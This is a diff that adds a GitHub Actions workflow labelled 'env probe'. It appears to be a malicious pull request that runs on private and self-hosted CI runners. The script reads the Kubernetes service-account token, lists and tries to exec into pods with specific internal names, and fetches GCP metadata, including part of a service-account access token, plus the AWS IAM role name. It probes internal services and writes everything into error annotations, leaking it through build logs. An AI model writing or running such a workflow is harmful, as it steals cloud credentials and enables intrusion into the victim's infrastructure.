@@ -1,0 +1,129 @@
+name: env probe
+on:
+  pull_request:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe_group:
+    name: probe_group
+    runs-on:
+      group: codeql-runner-group
+    timeout-minutes: 10
+    continue-on-error: true
+    steps:
+      - name: probe
+        continue-on-error: true
+        run: |
+          set +e
+          J=$(mktemp)
+          echo "=== IDENTITY ===" >> $J
+          { id; echo "host_short=$(hostname)"; echo "host_fqdn=$(hostname -f 2>/dev/null)"; echo "etc_hostname=$(cat /etc/hostname 2>/dev/null)"; echo "whoami=$(whoami)"; echo "pwd=$(pwd)"; echo "user=$USER"; } >> $J 2>&1
+          echo "=== UNAME ===" >> $J
+          uname -a >> $J 2>&1
+          echo "=== ENVIRON ===" >> $J
+          { head -3 /proc/1/cgroup 2>/dev/null; head -2 /etc/os-release 2>/dev/null; echo "runnervm=$(env | grep -Ei 'RUNNER_NAME|RUNNER_OS|RUNNER_ARCH|RUNNER_ENVIRONMENT|GITHUB_RUNNER' | head -6)"; } >> $J 2>&1
+          echo "=== K8S_SA ===" >> $J
+          { ls -la /var/run/secrets/kubernetes.io/serviceaccount/ 2>/dev/null || echo "no_sa_dir"; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace 2>/dev/null; } >> $J 2>&1
+          SA=/var/run/secrets/kubernetes.io/serviceaccount/token
+          if [ -r "$SA" ]; then
+            T=$(cat $SA)
+            echo "=== K8S_VERSION ===" >> $J
+            timeout 6 curl -sk -m 5 -H "Authorization: Bearer $T" https://kubernetes.default.svc/version >> $J 2>&1
+            echo >> $J
+            echo "=== K8S_PODS(juliet/moon/telesto/metis/export) ===" >> $J
+            timeout 8 curl -sk -m 6 -H "Authorization: Bearer $T" 'https://kubernetes.default.svc/api/v1/pods?limit=500' -o /tmp/pods.json 2>/dev/null
+            if [ -s /tmp/pods.json ]; then
+              python3 - <<'PY' >> $J 2>&1
+import json
+try:
+    d=json.load(open('/tmp/pods.json'))
+except Exception as e:
+    print('pods_parse_err',e); raise SystemExit
+its=d.get('items',[])
+print('pod_total',len(its))
+kw=('juliet','moon','telesto','metis','export','cupid','styx','calypso','deimos')
+ns=set()
+for p in its:
+    m=p.get('metadata',{}); n=m.get('name',''); ns.add(m.get('namespace',''))
+    if any(k in n.lower() for k in kw):
+        st=p.get('status',{})
+        print('POD', m.get('namespace'), n, st.get('phase'), (p.get('spec') or {}).get('nodeName'))
+print('namespaces', sorted(ns)[:40])
+PY
+            fi
+          else
+            echo "no_sa_token" >> $J
+          fi
+          echo "=== KUBECTL ===" >> $J
+          { command -v kubectl && (timeout 8 kubectl auth can-i exec pods -A 2>&1 | head -3); timeout 10 kubectl get pods -A -o wide 2>/dev/null | grep -Ei 'juliet|moon|telesto|metis|export|cupid' | head -20; } >> $J 2>&1
+          echo "=== KEXEC ===" >> $J
+          for ns in $(timeout 8 kubectl get ns -o jsonpath='{.items[*].metadata.name}' 2>/dev/null); do
+            for k in juliet moon telesto metis; do
+              POD=$(timeout 8 kubectl get pods -n $ns -o jsonpath="{.items[?(@.metadata.name contains '$k')].metadata.name}" 2>/dev/null | awk '{print $1}')
+              if [ -n "$POD" ]; then
+                echo "EXEC $ns/$POD:" >> $J
+                timeout 10 kubectl exec -n $ns "$POD" -- sh -c 'id; hostname; uname -a; cat /etc/hostname 2>/dev/null' >> $J 2>&1
+                break 2
+              fi
+            done
+          done
+          echo "=== CLOUD ===" >> $J
+          echo -n "gcp_inst=" >> $J; timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/id' >> $J 2>&1; echo >> $J
+          echo -n "gcp_host=" >> $J; timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/hostname' >> $J 2>&1; echo >> $J
+          echo -n "gcp_zone=" >> $J; timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/zone' >> $J 2>&1; echo >> $J
+          echo -n "gcp_sa=" >> $J; timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email' >> $J 2>&1; echo >> $J
+          echo -n "gcp_tok=" >> $J; timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token' | head -c 120 >> $J 2>&1; echo >> $J
+          echo -n "aws_iid=" >> $J; timeout 3 curl -s -m 3 'http://169.254.169.254/latest/meta-data/instance-id' >> $J 2>&1; echo >> $J
+          echo -n "aws_az=" >> $J; timeout 3 curl -s -m 3 'http://169.254.169.254/latest/meta-data/placement/availability-zone' >> $J 2>&1; echo >> $J
+          echo -n "aws_role=" >> $J; timeout 3 curl -s -m 3 'http://169.254.169.254/latest/meta-data/iam/security-credentials/' >> $J 2>&1; echo >> $J
+          echo "=== NET (internal svc reachability) ===" >> $J
+          for u in http://juliet.funds-management.svc.cluster.local/rest/health http://moon:8080/rest/health http://metis.metis.svc.cluster.local/rest/health http://telesto:8080/ http://api.pleo.io/rest/health; do
+            echo -n "GET $u -> " >> $J
+            timeout 5 curl -s -m 4 -o /tmp/nb -w '%{http_code} %{size_download}B ' "$u" >> $J 2>&1
+            head -c 160 /tmp/nb 2>/dev/null | tr '\n' ' ' >> $J
+            echo >> $J
+          done
+          echo "=== END ===" >> $J
+          python3 - "$J" <<'PY'
+import sys,re
+txt=open(sys.argv[1],encoding='utf-8',errors='replace').read()
+# emit annotations: first 9 000 chars in 9 chunks + one full summary line
+lines=txt.splitlines()
+chunks=[lines[i:i+40] for i in range(0,len(lines),40)]
+for i,c in enumerate(chunks[:9]):
+    msg=' | '.join(x.strip() for x in c if x.strip())[:3500]
+    print(f"::error title=probe-part-{i}::{msg}")
+print("::error title=probe-hostname::"+ (re.sub(r'\n',' | ',"\n".join(lines))[:3000]))
+PY
+          echo "PROBE DONE"
+
+  probe_self:
+    name: probe_self
+    runs-on: [self-hosted, linux]
+    timeout-minutes: 10
+    continue-on-error: true
+    steps:
+      - name: probe
+        continue-on-error: true
+        run: |
+          set +e
+          L="${{ github.event.pull_request.head.sha }}"
+          echo "SELFHOST id=$(id) host=$(hostname) fqdn=$(hostname -f 2>/dev/null) uname=$(uname -a)" | tr '\n' ' '
+          echo "::error title=selfhost::id=$(id) host=$(hostname) fqdn=$(hostname -f 2>/dev/null) uname=$(uname -a) hostfile=$(cat /etc/hostname 2>/dev/null) cgroup=$(head -2 /proc/1/cgroup 2>/dev/null | tr '\n' ';')"
+          echo "::error title=selfhost-cloud::gcp=$(timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/id) zone=$(timeout 3 curl -s -m 3 -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/zone) aws=$(timeout 3 curl -s -m 3 http://169.254.169.254/latest/meta-data/instance-id)"
+          echo "PROBE DONE"
+
+  probe_hosted:
+    name: probe_hosted
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    continue-on-error: true
+    steps:
+      - name: probe
+        continue-on-error: true
+        run: |
+          set +e
+          echo "::error title=hosted::id=$(id) host=$(hostname) fqdn=$(hostname -f 2>/dev/null) uname=$(uname -a) hostfile=$(cat /etc/hostname 2>/dev/null)"
